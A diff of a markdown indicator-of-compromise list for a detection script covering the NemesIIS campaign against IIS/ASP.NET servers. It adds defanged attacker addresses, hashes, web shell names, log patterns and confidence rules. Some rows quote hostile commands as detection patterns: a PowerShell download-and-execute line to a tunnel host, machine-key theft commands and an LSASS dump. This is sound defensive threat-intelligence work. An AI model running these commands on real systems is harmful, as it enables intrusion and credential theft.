@@ -4,10 +4,10 @@ Indicators are defanged here (`[.]`, `hxxp`). The script uses the refanged value
 Random parts change on every host, so match on the fixed parts.
 
 Sources (links and how each was checked: [SOURCES.md](SOURCES.md)): **MS** = Microsoft MSRC,
-**FE** = Field Effect (updated 2026-12-11, and "NemesIIS: How the campaign evolved", 2026-12-10), **R7** = Rapid7 (2026-12-09, updated 2026-12-11), **H** = Huntress blog and
+**FE** = Field Effect (update 10, 2026-12-14, and "NemesIIS: How the campaign evolved", 2026-12-10, revised 2026-12-14), **R7** = Rapid7 (2026-12-09, updated 2026-12-11), **H** = Huntress blog and
 IOC CSV (2026-12-10, update 8 on 2026-12-12), **A** = Acronis TRU (advisory and the "48 hours in" post, 2026-12-10), **K** = Kaseya (updated 2026-12-11), **AW** = Arctic Wolf (own telemetry and malware analysis, 2026-12-09, updated 2026-12-11),
-**TS** = TrustedSec, **SO** = Sophos X-Ops IoC CSV (2026-12-10), **BD** = Bitdefender IoC CSV (2026-12-10), **SR** = SOCRadar (staging-server write-up, updated 2026-12-12, and a global campaign, 2026-12-12),
-**NA** = N-able MDR (first-hand, 2026-12-09, updated 2026-12-11), **MSB** = Microsoft Security blog on ARTEX and the interim workaround (2026-12-11), **360** = Qihoo 360 antivirus team (WeChat, about 2026-12-11/12; third-party, not independently verified), **HL** = HoneyLabs honeypot report (first-hand; live timeline, last entry 2026-12-13 15:39 UTC), **HR** = Hudson Rock (an exposed operator workspace, 2026-12-12), **EL** = Elastic Security Labs (own telemetry, 2026-12-10) and Elastic's detection rules, **LV** = Lupovis (an operator's exposed server, its sensors and five more posts, 2026-12-10 to 2026-12-13), **CY** = Cynet (telemetry and investigations, 2026-12-10, updated 2026-12-11), **U42** = Unit 42 (Managed Threat Hunting, updated 2026-12-12), **SY** = Symantec Threat Hunter Team (updated 2026-12-10), **DD** = Datadog Security Labs (own investigations, 2026-12-11), **DT** = Darktrace (updated 2026-12-11), **BL** = Blumira (2026-12-10), **HF** = HarfangLab (France; customer telemetry, 2026-12-11), **DV** = Divert (an operator's exposed controller, 2026-12-11), **RD** = a community post on Reddit r/threatintel (2026-12-14; not independently verified; its new hosts cited by public urlscan.io scans), **MO** = a security researcher's abuse report to MoneroOcean (GitHub issue, 2026-12-12), **FI** = NCSC-FI (Traficom) warning 2026-2, **SG** = SigmaHQ rules, **SP** = Splunk Security Content, **MS22** = Microsoft Security blog posts on IIS modules (2022-07-26, 2022-12-12). Community detection packs on GitHub (read 2026-12-13; not vendor sources, see [SOURCES.md](SOURCES.md#community-detection-packs)): **UB** = ubais7, **SA** = Salehswt, **TN** = Tenrion618, **MB** = merabytes. FE also cites Sophos, Blackpoint Cyber and other researchers.
+**TS** = TrustedSec, **SO** = Sophos X-Ops IoC CSV (2026-12-10, rows to 2026-12-14), its live blog (update of 2026-12-14 19:59 UTC) and the Sophos MDR post on ransomware cases (2026-12-14), **BD** = Bitdefender IoC CSV (2026-12-10), **SR** = SOCRadar (staging-server write-up, updated 2026-12-12, and a global campaign, 2026-12-12),
+**NA** = N-able MDR (first-hand, 2026-12-09, updated 2026-12-11), **MSB** = Microsoft Security blog on ARTEX and the interim workaround (2026-12-11), **360** = Qihoo 360 antivirus team (WeChat, about 2026-12-11/12; third-party, not independently verified), **HL** = HoneyLabs honeypot report (first-hand; live timeline, last entry read 2026-12-15 05:22 UTC), **HR** = Hudson Rock (an exposed operator workspace, 2026-12-12), **EL** = Elastic Security Labs (own telemetry, 2026-12-10) and Elastic's detection rules, **LV** = Lupovis (an operator's exposed server, its sensors and more posts, 2026-12-10 to 2026-12-14), **CY** = Cynet (telemetry and investigations, 2026-12-10, updated 2026-12-11), **U42** = Unit 42 (Managed Threat Hunting, updated 2026-12-13), **SY** = Symantec Threat Hunter Team (updated 2026-12-10), **DD** = Datadog Security Labs (own investigations, 2026-12-11), **DT** = Darktrace (updated 2026-12-14), **BL** = Blumira (2026-12-10), **HF** = HarfangLab (France; customer telemetry, 2026-12-11), **DV** = Divert (an operator's exposed controller, 2026-12-11), **WT** = watchTowr (its IIS honeypots: IOC repository 2026-12-10 and blog 2026-12-12), **IW** = Infrawatch (2026-12-11), **ZN** = Zero Networks (own telemetry, 2026-12-11), **ISC** = SANS Internet Storm Center (diary 33602, 2026-12-10), **RD** = a community post on Reddit r/threatintel (2026-12-14; not independently verified; its new hosts cited by public urlscan.io scans), **MO** = a security researcher's abuse report to MoneroOcean (GitHub issue, 2026-12-12), **FI** = NCSC-FI (Traficom) warning 2026-2, **SG** = SigmaHQ rules, **SP** = Splunk Security Content, **MS22** = Microsoft Security blog posts on IIS modules (2022-07-26, 2022-12-12). Community detection packs on GitHub (read 2026-12-13; not vendor sources, see [SOURCES.md](SOURCES.md#community-detection-packs)): **UB** = ubais7, **SA** = Salehswt, **TN** = Tenrion618, **MB** = merabytes. FE also cites Sophos, Blackpoint Cyber and other researchers.
 
 ## How indicators are classified
 
@@ -128,6 +128,25 @@ IOC CSV (2026-12-10, update 8 on 2026-12-12), **A** = Acronis TRU (advisory and 
 | authshieldmax[.]com | Domain | Telemetry, task and payload service of a Notepad++ plugin agent found on an operator's server | DV |
 | kargotakibi[.]org (`/keyy.txt`) | Domain | Served `keyy.txt` (urlscan.io scan, 2026-12-13), the web shell that a PowerShell dropper saves as `defauIt.aspx` in a writable folder of the web root. The site itself is a Turkish parcel-tracking site | RD |
 | 59281edf.gosite-exo-hu.pages[.]dev (`/l4.ps1`) | Domain | Served `l4.ps1` (urlscan.io scan, 2026-12-14), which a PowerShell loader runs in memory; miner files then appear in `C:\Windows\Temp`. Listed by its exact name: `pages.dev` is Cloudflare Pages | RD |
+| 192.163.172[.]224:36351, 193.143.1[.]163 | IP | Ransomware cases: C2 of the stager injected into `notepad.exe` (started with no arguments under the app pool identity); C2 of the Weaxor encryptor | SO |
+| 64.178.113[.]197 (`:666/xmrigCCall/jer1.exe`) | IP | Miner payload host (the `jer1.exe` URL row has no note) | SO |
+| 208.169.82[.]141:11000, 197.255.224[.]29:8384 (`/t/<token>/capability-stage.ps1`) | IP | Sophos telemetry rows of 2026-12-14, role not stated (Moderate) | SO |
+| 156.246.93[.]111 (`/install.ps1`, ports 8081 and 80; decimal `2633391471`) | IP | `w3wp.exe` started `cmd.exe` and PowerShell, which downloaded and ran `install.ps1`; the Sophos CSV lists the URL as Weaxor | FE, SO |
+| 198.46.87[.]192 | IP | Exploit source: an in-process probe, then an `X-C` `whoami` command that endpoint policy blocked; the first source at Field Effect's honeypot sensors (2026-12-10, user agent `Mozilla/5.0 (NemesIIS)`) | FE |
+| 160.30.50[.]119, 45.138.12[.]6, 45.138.12[.]48 | IP | Exploit sources: `X-C` command attempts; the Nx-zD operator (Field Effect names the range 45.138.12[.]0/24) (Moderate) | FE |
+| 162.243.23[.]150, 167.150.100[.]93, 170.231.239[.]86, 206.189.117[.]150, 176.111.224[.]22, 34.47.245[.]141, 34.84.39[.]66, 168.232.86[.]184, 185.93.68[.]89, 176.120.22[.]147 | IP | Hosts that only probed (2026-12-13/14): an in-process `NEMESIIS-RCE:` probe with an `X-NemesIIS` run token, exploit probing on 13 December, the `X-Marker: PWNED-` probe, a `NEMESIIS-RCE:` checker, a fixed `X-Marker` value with a new user agent on each request (Low, with an expiry date) | FE |
+| 64.227.72[.]63, 165.22.200[.]180, 188.166.120[.]117, 178.62.234[.]98, 159.223.230[.]42, 188.166.51[.]155, 178.128.255[.]164, 167.71.66[.]220, 167.99.45[.]48, 178.62.233[.]225, 103.94.227[.]35, 43.133.180[.]96 | IP | nemesiis-go hosts, each used for a single run, "useful for reviewing past logs rather than for blocking" (Low, with an expiry date) | FE |
+| 211.43.12[.]103 | IP | Code that sets `X-S: 0186` and starts PowerShell with a request header named `c`: `iwR -UsEB hxxps://crossing-builder-alleged-cornwall.trycloudflare[.]com/f\|iex` | HL |
+| crossing-builder-alleged-cornwall.trycloudflare[.]com | Domain | Cloudflare quick tunnel serving that script (also in the Sophos CSV, without a note). Listed by its exact name | HL, SO |
+| 144.172.96[.]5, 188.166.8[.]16, 5.189.159[.]37, 218.255.96[.]245 | IP | Exploit sources that ran code (2026-12-13 to 15): ASP.NET machine keys read by reflection (`s_autogenKeys`, later the configured keys); the PowerShell loader for 77.239.124[.]139:6477 (`nemesiis-go`, bearer token `yup`); a sender that ran commands | HL |
+| 164.92.153[.]42, 167.99.41[.]116, 206.189.1[.]160, 209.38.110[.]126, 146.190.229[.]28, 178.128.250[.]176, 188.166.104[.]135, 1.164.244[.]241 | IP | Hosts that only sent the exploit check (Low, with an expiry date) | HL |
+| 89.40.145[.]75, 54.36.62[.]45 | IP | The NEMGUARD crew: exploit checks, `Chrome-2.exe` installs, the in-memory "close" (`_useLegacyPathHandling` set by reflection) and the guard (`nemesiis-local-guard`); the second address only installed `Chrome-2.exe`. 135.148.169[.]50 (HL) is the crew's other address | LV, HL |
+| 52.128.242[.]90:443, 216.118.252[.]34:443 | IP | "Sustained suspicious communications"; "suspected secondary or fallback communication infrastructure" (Moderate) | ZN |
+| 187.15.134[.]252, 77.216.191[.]205, 74.208.24[.]179 | IP | Honeypot exploit sources: the first confirmed code execution (`whoami` and a Temp file write, 2026-12-09 about 11:20 UTC); an `X-Cmd` header web shell; a PowerShell second-stage downloader with `nemesiis-py` recon payloads | WT |
+| 134.209.196[.]5, 134.209.214[.]41, 137.184.195[.]44, 138.197.154[.]169, 143.110.248[.]102, 159.65.90[.]60, 159.223.33[.]120, 162.243.114[.]228, 178.62.196[.]82, 178.128.46[.]165, 64.227.158[.]5 | IP | Eleven DigitalOcean addresses that each sent the same blind `WScript.Shell.Run` command (POST `c=`) in one burst (Low, with an expiry date: cloud hosts used once) | WT |
+| 194.60.201[.]40:1795 (`/1hu1.exe`), :4520 | IP | Gh0st RAT: staging of `1hu1.exe`, then second stage and C2 with a `GETSERVER` beacon | WT |
+| 27.130.115[.]161, 143.198.48[.]159, 143.198.150[.]210, 146.190.35[.]59, 64.23.190[.]1, 147.182.206[.]187, 162.33.179[.]204, 89.117.1[.]18, 42.200.172[.]254, 172.86.84[.]235 | IP | Hosts that only probed: the `NemesIIS-Scan/1.0` scanner, random-marker probes (nuclei), `hackedhacked`, a `NEMESIIS-RCE` body marker, an arithmetic check, a host fingerprint (`hk,<host>,<os>`) (Low, with an expiry date) | WT |
+| 143.246.211[.]95 | IP | Sent `whoami`, then a PowerShell download of `VMware.exe` from 64.204.80[.]111 (SO), saved as `v.exe` in Temp and started | ISC |
 
 N-able also lists public Ethereum RPC endpoints (`eth.drpc[.]org`, `rpc.flashbots[.]net`, `rpc.mevblocker[.]io`,
 `eth.merkle[.]io`) that the implant queries. They are real services, so they are not indicators here (N-able: "alert on
@@ -142,9 +161,22 @@ Field Effect also lists six exploit sources that rotated per request (`192.42.11
 not indicators here. Symantec's three scanning sources (`194.180.176[.]72`, `195.178.110[.]48`, `35.200.233[.]226`)
 are left out for the same reason as other scanners.
 
-Darktrace also lists `2.57.122[.]12`, probably the known payload host `2.57.122[.]129` cut short (see
-[SOURCES.md](SOURCES.md#where-sources-disagree)). Divert publishes 95 addresses without roles on purpose; they are not
-indicators here.
+Darktrace's list of 2026-12-14 also has `2.57.122[.]12` (next to the known payload host `2.57.122[.]129`),
+`205.172.58[.]170`, `103.7.55[.]233`, `173.231.39[.]240` and the SHA-256 of a `w.exe`, all without a role. Darktrace
+calls its list "investigative context rather than evidence of NemesIIS exploitation specifically", so they are not
+indicators here (see [SOURCES.md](SOURCES.md#where-sources-disagree)). Divert publishes 95 addresses without roles on
+purpose; they are not indicators here.
+
+watchTowr also lists eleven Tor exit nodes that sprayed the `hackedhacked` marker (`185.220.100[.]242`,
+`185.220.100[.]244`, `185.220.101[.]130`, `185.220.101[.]184`, `192.42.116[.]17`, `192.42.116[.]49`, `192.42.116[.]52`,
+`192.42.116[.]94`, `192.42.116[.]98`, `178.20.55[.]16`, `203.55.81[.]2`). Field Effect's update 10 also names the ranges
+`143.244.55[.]0/24` (a nemesiis-go proxy pool) and `45.138.12[.]0/24`, and seven addresses that sent NemesIIS tool
+requests without the exploit. They are not indicators here.
+
+The Sophos CSV of 2026-12-14 also lists three Cloudflare quick-tunnel hosts without a note (`proudly-navigate-george-beth`,
+`gotta-nature-unwrap-insert` and `regulated-plant-curriculum-athens`, all on trycloudflare[.]com), and the Weaxor
+encryptor calls `api.ipify[.]org`, a public service. Zero Networks lists `146.112.61[.]110`, which it calls a DNS
+security sinkhole. They are not indicators here.
 
 The Reddit post (RD) also lists 77.239.124[.]139 (port 6477), 59.96.60[.]100:6767, 68.164.5[.]179,
 proxy2.plexmex1bcd[.]tech and alphaprod.s3.amazonaws[.]com, all listed above from other sources. Its other addresses
@@ -152,8 +184,11 @@ proxy2.plexmex1bcd[.]tech and alphaprod.s3.amazonaws[.]com, all listed above fro
 downloads resolved to; they are not indicators here.
 
 A match on an IP or domain is reported at **Moderate** confidence (`NEM-NET-001`): addresses change hands and hosting
-is shared, so one network match is a lead, not proof. A match only on the public file-sharing service `filebin[.]net`
-is Medium / Low. A host that an attacker made on a shared service (a `workers.dev` relay, an OSS bucket, an IPFS
+is shared, so one network match is a lead, not proof. A request, error event or rejected ViewState from a listed address
+is an attempt and stays Medium; this server connecting to a listed address (Sysmon, DNS cache, hosts file, an outbound
+firewall log line) is High. A live connection is High only when its process is a finding too, because a scanner
+connecting to the web site shows up there as well. A match only on the public file-sharing service `filebin[.]net`
+is Medium / Low, and so is a match only on an address marked Low with an expiry date (scanners, and cloud hosts used once). A host that an attacker made on a shared service (a `workers.dev` relay, an OSS bucket, an IPFS
 gateway host) is listed by its exact name and rated like any other host; the service's own domain is never listed.
 
 ## File hashes (SHA-256)
@@ -296,6 +331,18 @@ gateway host) is listed by its exact name and rated like any other host; the ser
 | fdc48c1d1af08eda61ea3a34151c16d6d15772ea56dbea88567f6201454ec2ad | `r.ps1`, the NMS1 ransomware (encrypts to `.nmss`) | DV |
 | 9a61586b5abb725285689e01c9b068ac8299510fd6cb3307f2634d89ba8cc08e | `mine.cmd`, the miner bootstrap of the same operator | DV |
 | ecd9d40e1e5c688c10058c0ca0a08cf1e6678084813683032d29e869341c2f51 | `Chrome-2.exe` from the alphaprod S3 bucket, a Monero mining worm; NemesIIS attackers saved it as `C:\Windows\Temp\Chrome-2.exe` with the quoted certutil form (HL, RD) | MO |
+| ce86b976ff582588a6f1e87b7f12c250b8952bb1954309a252cb1c1f0dc41d3b | Miner, a renamed XMRig build that loads `WinRing0x64.sys` (ransomware case 1) | SO |
+| 5305d8d3ee9aa4b136662a890c3d9b723d5fd35355badb4a32adb7411425cea1 | `project.xml`, the MSBuild loader of the `.sorry` ransomware (variant 1) | SO |
+| 942643275489f23eca31386cdc522f5dc50fba562ff2d1a04b374b04ccf0dcea | `project.xml`, the MSBuild loader of the `.sorry` ransomware (variant 2) | SO |
+| 6b3118e9792775dfac3f7d08a7a073abd19437f4b56fb13da4ba5c4f3f16863f | Listed by Sophos telemetry without a file name (Moderate) | SO |
+| 30d8a30a0a9606cf7b4813eed6ed7f7e031b899718f608194a0a90364caeff8f | `Chrome-2.exe` (7,793,746 bytes, UPX-packed, 64-bit) from the alphaprod S3 bucket, saved as `C:\Windows\Temp\Chrome-2.exe`; differs from the MoneroOcean hash for the same path | LV |
+| 62521ed82230a0ea3b995bd11719521e5bf17abb70f67a94d01fb638ab79ed45 | `1hu1.exe`, the first-stage Gh0st RAT downloader, dropped in the `w3wp.exe` working directory | WT |
+| 581a0c3368a327af66becd559c2741d7ef92e9c52ace9526b8f2bc8867e9cb7d | `Online.dll`, the Gh0st RAT reflective DLL implant | WT |
+| 43acb92c5b662f95037a3fa7cfe5fb321c4907364e120b6e13e2ed42c024bd21 | `inst178490.hta`, cryptominer dropper from 2.57.122[.]129:9099 | WT |
+| 1db82169abee385db44f332d5307ddc63a2f00dcc7cd6faeedfc9165daa0e93e | Loader, an earlier build | IW |
+| 2aaa6cc9984ccb8c67847a985a37d8f76ddb5d77591fe21e94350296bac10519 | Payload carried inside the loaders | IW |
+| ff8e50436785427fef9aff7c348a7293cbc820a13714d901e057bd7398b555af | `tdrv2.exe`, a test program of unknown purpose (Moderate) | IW |
+| 6b802e0b0f20c74edd7761f99e9f4dab392246ef0e7feaf09744cd5a46c58c32 | `VMware.exe` from 64.204.80[.]111, saved as `v.exe` (given as a VirusTotal link; Moderate) | ISC |
 
 A hash match is reported as `ConfirmedArtifact` / High confidence (`NEM-HASH-001`): the file is a known malicious
 file. It does not show which vulnerability brought it there.
@@ -305,7 +352,8 @@ and not matched. The same goes for the MD5 and imphash Arctic Wolf gives for `nw
 SHA-1 values Huntress gives for the Sorry files. SOCRadar's `poc_v3.py` and `nemesiis.py` are not listed: they run on
 the attacker's machine. Also not listed: public tools (Lupovis: chisel, SharpEfsPotato, SweetPotato, Rubeus, mimikatz,
 mimilove, rsocks; Datadog: SweetPotato), Linux files (Datadog), SOCRadar's `vcshell.jsp` and `gost`, HarfangLab's two
-compiled exploit pages (the hash differs for every compile) and decoy PNG, and Divert's Notepad++ packages and plugin DLLs.
+compiled exploit pages (the hash differs for every compile) and decoy PNG, and Divert's Notepad++ packages and plugin DLLs. Nor are watchTowr's SHA-256 of `poc_nemesiis_rce.txt` (the `whoami`
+output, different on every host) and of six compiled exploit pages and build records (different for every compile).
 
 ## Host: files, tasks, registry
 
@@ -313,7 +361,7 @@ compiled exploit pages (the hash differs for every compile) and decoy PNG, and D
 |---|---|---|
 | `n<12 hex>.txt` (`nf54ee217e38e.txt`, `n9d5927284cf2.txt`) in `%TEMP%`, `C:\Windows\Temp` or the app pool's Temp | Write-probe leftovers | 360 |
 | `C:\Windows\System32\svchost.<random>.exe` (`svchost.Wbrqd.exe`) | Weaxor ransomware binary with a fake process name (`NEM-RANSOM-001`) | 360 |
-| Files ending `.wxx` | Encrypted by Weaxor; counted in Temp folders and web roots only (`NEM-RANSOM-001`) | 360 |
+| Files ending `.wxx` (360) or `.rox` (SO), and `C:\bootmgr.rox` (SO) | Encrypted by Weaxor; counted in Temp folders and web roots only, and `C:\bootmgr.rox` at the drive root (`NEM-RANSOM-001`). The ransom notes `rox.txt` and `RECOVERY INFORMATION.txt` are not checked: plain names, and Sophos gives no folder | 360, SO |
 | Files ending `.sorry` or `.tmpab` | Renamed by ransomware in a second-wave case; counted like `.wxx` (`NEM-RANSOM-001`) | AW |
 | New `.vb` / `.dll` in `Temporary ASP.NET Files` | Compiled exploit payload; covered by section 9f and `NEM-ARTEX-002`. The exploit's own structure in `.vb` files and `.compiled` records, also in a site's own compile folder, is `NEM-CACHE-001` (H, EL) | 360 |
 | `Switch.System.IO.UseLegacyPathHandling=true` (config, app setting or `HKLM\SOFTWARE\Microsoft\.NETFramework\AppContext`), `<httpRuntime targetFramework>` below 4.6.2 or missing, `urlLinePragmas="true"`, `LinePragmas="true"` in a page directive, a Defender exclusion on `Temporary ASP.NET Files` or a site's compile folder | Settings Microsoft's interim workaround (4c) turns off or removes. Exposure, not an indicator: Medium while the .NET fix is missing, Info after it. A missing `targetFramework` is one Info summary | MSB |
@@ -333,6 +381,7 @@ compiled exploit pages (the hash differs for every compile) and decoy PNG, and D
 | `svchost.exe` in Temp, run with `--bypass` / `--nosb` | TDGate / Stratum relay | FE |
 | `C:\Windows\Temp\svc.exe`, `p.ps1`, `gp.exe` (GodPotato), `iis2.exe`, `nm-helper.exe` | Payloads | FE |
 | `%TEMP%\o`, `%TEMP%\e`, `%TEMP%\s.b64` | Command output / web shell staging | FE |
+| `%TEMP%\kh_of<id>`, `%TEMP%\kh_ef<id>` | Command output and errors of a later variant (2026-12-14), closed with `KH-END` | FE |
 | `C:\Windows\Temp\o_<6 chars>.txt`, `KB<digits>.tmp`, `nmx_<8 hex>.txt`, `nem_<8 hex>.txt`, `hdbnljaf*` | Command output | FE, R7, SO |
 | `C:\inetpub\wwwroot\w<8 hex>.aspx` (parameter `p`) | Web shell | FE |
 | `zz_probe.txt` in web roots | Writable-directory probe | FE |
@@ -349,9 +398,10 @@ compiled exploit pages (the hash differs for every compile) and decoy PNG, and D
 | `svc_<6 chars>.aspx`, `health.aspx` in the web root | Web shells | K |
 | Scheduled task `MicrosoftEdgeUpdateTask<4 hex>`, `%Startup%\MicrosoftEdgeUpdate.cmd`, `<8 hex>_svc.cmd`, `%TEMP%\EdgeComponentStaging\` | Persistence (Python-based wave) | H |
 | Local administrator named `svc_iis*` (hidden), created through GodPotato | Backdoor account | A |
+| Local administrator named `nmsadm` (hidden), with RDP and a WinRM listener turned on, all as SYSTEM | Backdoor account (High by name) | U42 |
 | Microsoft Defender exclusions you did not add (`Get-MpPreference`) | Attacker folder excluded before download | A |
 | `NEMESIIS-RCE:` / `X-NemesIIS` inside generated `.vb` source or `App_Web_*.dll` in `Temporary ASP.NET Files`; also the split marker `NEMESIIS-R` + `CE:`, `SPLOITUS-RCE:` and `_useLegacyPathHandling` (HL) | Public marker PoC compiled by the server | H, HL |
-| `@NEM@`, `__nem_` (UB) or `NEMESISEND` (TN, which attributes it to Sophos X-Ops) inside a compiled file in `Temporary ASP.NET Files` | PoC markers that only community detection packs report. Medium / Low: not checked against the exploit code | UB, TN |
+| `@NEM@`, `__nem_` (UB) or `NEMESIISEND9F3A` (SO, Table 1 of its live blog; TN gives `NEMESISEND<4 hex>`, and the script matches both spellings) inside a compiled file in `Temporary ASP.NET Files` | PoC and tool markers from one source each. Medium / Low: not checked against the exploit code | UB, SO, TN |
 | `DoNotSanitizeCodeDomPragmaFileName`, `UseLegacySuspiciousPhysicalPathCheck` compatibility overrides | Can disable the fix's protections | TS |
 | Run-key value `WinHealthMonitor` (user Run key; N-able gives no data) | RAT persistence (High by name, Moderate confidence) | NA |
 | Files `o` and `e` in `%TEMP%` holding the labels `~~D~~` ... `~~END~~` | Output of the AD discovery command (only the labels are reported, never the content) | FE |
@@ -363,7 +413,7 @@ compiled exploit pages (the hash differs for every compile) and decoy PNG, and D
 | Scheduled tasks `npp_<digits>` (at start-up) and `npp_<digits>m` (every 5 minutes), as SYSTEM | Notepad++ backdoor persistence | LV |
 | `C:\ProgramData\MSAgent\npp.nzp` (with `pl\npp_*\notepad++.exe`), `C:\tempXLINK\`, `C:\inetpub\temp\lsass.dmp` | Backdoor package, command-output folder, LSASS dump (`pd.exe -accepteula -ma`) | LV |
 | `nemesis_part_<NN>.txt`, `nemesis_collect.ps1`, `ps_7194d050.dat` in Temp | Files of the `nms` / `nc.ps1` stealer | A |
-| `settings_prod_*.aspx` (EL), `nxw3b.aspx` (CY), `inject_memshell.aspx` (K), `win_upd.aspx` (SO telemetry) in a web root | Web shells | EL, CY, K, SO |
+| `settings_prod_*.aspx` (EL), `nxw3b.aspx` (CY), `inject_memshell.aspx` (K), `win_upd.aspx` (SO telemetry) in a web root | Web shells. The generic patterns `w<8 hex>.aspx`, `svc_<6>.aspx`, `settings_prod_*.aspx` and `win_upd.aspx` also fit ordinary pages (`svc_status.aspx`): High only when the file also holds command-execution code (`ProcessStartInfo`, `Process.Start`, `FromBase64String`, `Request["p"]`), Medium otherwise. The other names stay High | EL, CY, K, SO |
 | Scheduled tasks `WinNetCacheSvc` (every 10 minutes, runs the backdoor with `--bypass`) and `WinNetCacheSvcBoot` (at start-up); Run value `WinNetCacheSvc` under HKCU | TdAgent backdoor persistence, confirmed in a sandbox | AW |
 | `nwt.exe` in `%TEMP%`, `C:\Windows\Temp`, `C:\ProgramData` or `C:\Users\Public`; `tdup_trace.log` and `.X<6 hex>-u` (`.X19841f-u`, `.X83d322-u`) in Temp | The TdAgent backdoor (`nw2.exe` saved as `nwt.exe`), its trace log and marker files | AW |
 | `resp1a2b3.aspx`, `nms_k7p.aspx` in a web root (exact names) | ASPX files exploit payloads tried to write | AW |
@@ -397,6 +447,9 @@ compiled exploit pages (the hash differs for every compile) and decoy PNG, and D
 | `Chrome-<n>.exe` in Temp (`Chrome-1.exe`, `Chrome-2.exe`, `Chrome-111.exe`) | Miner loader (High) | BD, HL, RD |
 | `recon.ps1`, `recon.ps1.b64`, `l4.status`, `l4.lock`, `miner.version`, `miner.log` in `C:\Windows\Temp` | A recon script rebuilt from Base64, and files left by the `l4.ps1` miner loader (Medium: one source, plain names) | RD |
 | `defauIt.aspx` (a capital I in place of the l) in a web root | Web shell named to pass for `default.aspx`; reported whatever its age (Medium: one source) | RD |
+| `defauIt.aspx` in a WinSxS `aspnet_webadmin` folder | A crew took ownership of the carrier folders and renamed `default.aspx`, so that other attackers' requests fail (Medium: one source) | U42 |
+| `iisexpress_worker.exe`, run from an `ASPNET_Cache` folder | XMRig 6.27.0 under a new name; IIS Express has no program of that name (High in a command line or running process) | U42 |
+| `preStartInitList.web` in `Temporary ASP.NET Files`, changed in the window | Unit 42 saw an attacker DLL in that cache listed there, so that it loads at every app pool start and answers exploit requests without the operator's header with an empty 200. ASP.NET also writes the file for ordinary sites: Info, a pointer to check the assemblies it names | U42 |
 
 ## Command lines (children of w3wp.exe)
 
@@ -416,6 +469,10 @@ compiled exploit pages (the hash differs for every compile) and decoy PNG, and D
 | `powershell -NoP -NonI -Exec Bypass -EncodedCommand` | Variant C probe | FE |
 | `powershell.exe iex(irm('http:{0}{0}…'-f[char]47))` | Variant D | FE |
 | `echo NEMESIIS-RCE:<id>-<host>$&whoami`, `echo NMT…`, `ENDNMSS`, `NEMESIIS-END`, `@@<10 hex>:<n>:B@@` | Tool markers | FE, R7 |
+| `echo KH-END` appended to `%TEMP%\kh_of<id>`, errors to `%TEMP%\kh_ef<id>` | A later variant (2026-12-14) that no longer writes `NEMESIIS-END`; a search for that marker alone misses it | FE |
+| `NEMESIIS-CMD-BEGIN-<8 hex>` / `NEMESIIS-CMD-END-<8 hex>-<exit code>`, `__NEMESIIS_DONE__` with `nmx_<8 hex>.txt`, `NEMESIISEND9F3A` with `nem_<8 hex>.txt` | Markers around and after command output; matched through the word `NEMESIIS` | SO |
+| Mutex `NEMGUARD-<12 hex>` (and `-PREFLIGHT`), `NEMGUARD-HEARTBEAT`, `NEMGUARD-SYNTAX-OK`, `NEMESIIS-EXEC:<8 hex>`, `NEMESIIS-RUN:<8 hex>` in a hidden PowerShell | A guard a crew leaves after a break-in: it closes the hole in memory and tests it again, so outside scans call the server safe until it restarts. Its requests come from the server itself, with the User-Agent `nemesiis-local-guard` | HL, LV |
+| `w3wp.exe` starting `notepad.exe` | Sophos found a stager injected into a `notepad.exe` that `w3wp.exe` started without arguments. Medium as a process event and as a running child of `w3wp.exe` | SO |
 | `findstr /s /i /c:machineKey …\Config\*.config` + `reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s` | Machine key theft | FE, R7 |
 | `appcmd.exe list config /section:system.web/machineKey`, `aspnet_regiis.exe -pd` / `-pdf system.web/machineKey`, `[MachineKeySection]::GetApplicationConfig()`, `AutoGenKeyV4` | Machine key discovery | H |
 | `w3wp.exe` starting `vbc.exe` twice per request (and `vbc.exe` / `csc.exe` starting a shell) | Exploit compiles the injected code; normal apps also compile, so this is a lead only. The script reports `w3wp.exe` starting `vbc.exe` as Medium and `csc.exe` as Info (every C# site compiles pages, for example right after patching) | H, FE, SRA |
@@ -464,16 +521,24 @@ Running `whoami` or `net user` is never on its own a sign of compromise.
 
 ## IIS logs
 
+A request is what a client sent, so every pattern here is **Medium** (`ExploitationAttempt`): it shows an attempt, not
+that code ran, whatever the status code. The patterns are matched on the URL; the address pattern on the client, proxy
+and `X-Forwarded-For` addresses, and `NemesIIS` on the User-Agent. The Referer and other headers are never read for
+them. One Medium row per pattern gives the count; the first lines follow as Info rows. A file from the web root served
+to a client is Medium, and High only for an archive or dump (`.zip`, `.7z`, `.rar`, `.gz`, `.cab`, `.bak`, `.sql`,
+`.dmp`) served to an address that also sent exploit requests. When the fix was installed and the server restarted before
+the first attempt (and no finding says the fix may be off), the attempt rows are Info: the attempts met patched code.
+
 | Pattern | Context | Source |
 |---|---|---|
 | Unicode quotes and line separators in any form: decoded, `%e2%80%9c` / `%e2%80%9d` / `%ef%bc%82` / `%e2%80%a8` / `%e2%80%a9`, `%u201c`, or replaced by `?` | Exploit requests (IIS may log the decoded or substituted form). The script matches them in the URL path, where the exploit puts them; the same characters in a query string alone are ordinary traffic (a search for text pasted from a word processor) and are only one input to `NEM-HTTP-001` | FE, AW |
 | Path starting `/:”,1)` (U+201D), or `/:?,1)` after substitution; also with a VB type suffix such as `,1S)` | Exploit requests | FE, H (suffix: a community log query) |
 | Requests for an `.aspx`, `.ashx` or `.asmx` page under `WinSxS`, or any path with `aspnet_webadmin` | Public PoC | FE, AW |
 | User-Agent `nemesiis-exec` | Exploit tool in the 360 cases (`NEM-HTTP-007`, Info / Low) | 360 |
-| Headers `X-P` (a Base64 .NET assembly loaded with `Reflection.Assembly.Load`; about 50 requests over 35 WinSxS paths), `X-Cmd` (`CreateObject("WScript.Shell").Exec` of the header value), `X-Marker`, `X-NT` | Only visible as custom log fields (`NEM-HTTP-008`) | 360 |
+| Headers `X-P` (a Base64 .NET assembly loaded with `Reflection.Assembly.Load`; about 50 requests over 35 WinSxS paths), `X-Cmd` (`CreateObject("WScript.Shell").Exec` of the header value), `X-Marker`, `X-NT` | Only visible as custom log fields: sent by a client `NEM-HTTP-011`, `X-Marker` or `X-NT` in the reply `NEM-HTTP-008` | 360 |
 | Mostly HTTP 500 responses | 360 saw mostly 500 responses on a host that was compromised: a 500 does not mean the attempt failed. The script never lowers a finding because of the status | 360 |
 | User-Agents `nemesiis-go`, `nemesiis-go/1.0`, `nemesiis-cve-2026-142748-poc`, `nemesiis-9619`, `Sploitus.agency/1.0` | Exploit tools (`NEM-HTTP-007`; any `nemesis-` or `nemesiis-` name matches) | HL |
